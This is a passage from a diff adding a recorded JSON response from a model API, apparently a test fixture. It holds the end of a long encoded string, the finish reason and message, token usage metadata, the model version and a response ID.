pL0GDs8z/4d+aZ9X+8wOyN5B4I2kmNnWZf+52NZFlQCNVeLMj9iGQm97A69zVj13C1uvdyj0g2h6YnD4txPQkOeVPVjJZ2mTPIyVOfMrW8ZqtWDwEfKhhURmIaLYto74YRc+POS5g1STXr63dGX4s5Jv7nfQevR43kJhvRQi+pLLr16m6ycAIlmFaXgTZ6l7LnZaI5GLyN9xP6UbB7qabZDRNji37PrXbhzIcRJ+ZIx1dG1SNkxTYi2xY1egtLCljSZHi59l8TAAwUfKYD5oFb1+2NJJg92jnKG4LHrUmTAlVXdeT75yUlDBgEBUk1J2DLo8I5JT6m/C38Vu2MGy3Y9ft4uNf4aCnMYLp6gqgIcvg8V6t7QAucv8DWF2557y2z2bPgm8JczbhKnt7+cgVK7sjUjEqLiwWZ0e5/yluqRenKtEwCOqtBK6eR5uXDIyY9X9k4xox2B0tC9KIqMvOPhrI5Uk3ajux1qOdIIBwMzfGsOKJjEI2e+E47ZhXW3gQHCli47E4yQOovZ/7gx+Jh1yanlyeEsZ93GyPmIDMwqe00x0O4A659+ER05b0Wf6pHxB46pd5IR3HAoAEPdBJaPwHk1rmTxQXcIHRh5cvAdT0nm5BtyZqNV+DXSPyx8+brBx9Cm1QE8A9OwVJpncaWITrzaFRLB2fPifdeky2X/dCq1T//w55f5XE+u5dYgJoODVOTTQ1nkAH1TocNUra5TkhGDsVm+FDKLe/9sdcpNwK6SvRB9IR/ChzB5iSWXkkiqlX0ZqYfmKh0JxTQkHXWqE/wu1M/Nf+R5T1ioFKuB0X4QMvlS1QrN5Z+9cMSq4Hmea9FKy1weaoHjI1xNJi4qntSaTPyeJX3BcfuCLiXV84wzV1gc9EMp87BE81ZgakVLGofP/USHiB+E2N5vaXvQpQzsTM14mTOxvOCSka/cxkx/msi7ALO4xPjKETT30bN8KH/N8bOyMLDAv+oIyjaTzIqFUz/0bnH5Dy9TsuQ7HDiIcIdg=="
+      }
+     ],
+     "role": "model"
+    },
+    "finishReason": "STOP",
+    "index": 0,
+    "finishMessage": "Model generated function call(s)."
+   }
+  ],
+  "usageMetadata": {
+   "promptTokenCount": 18023,
+   "candidatesTokenCount": 538,
+   "totalTokenCount": 21322,
+   "promptTokensDetails": [
+    {
+     "modality": "TEXT",
+     "tokenCount": 18023
+    }
+   ],
+   "thoughtsTokenCount": 2761,
+   "serviceTier": "standard"
+  },
+  "modelVersion": "gemini-3.5-flash-lite",
+  "responseId": "T5kSa_PIGNGQ3boPnbPD6AU"
+ }
+}
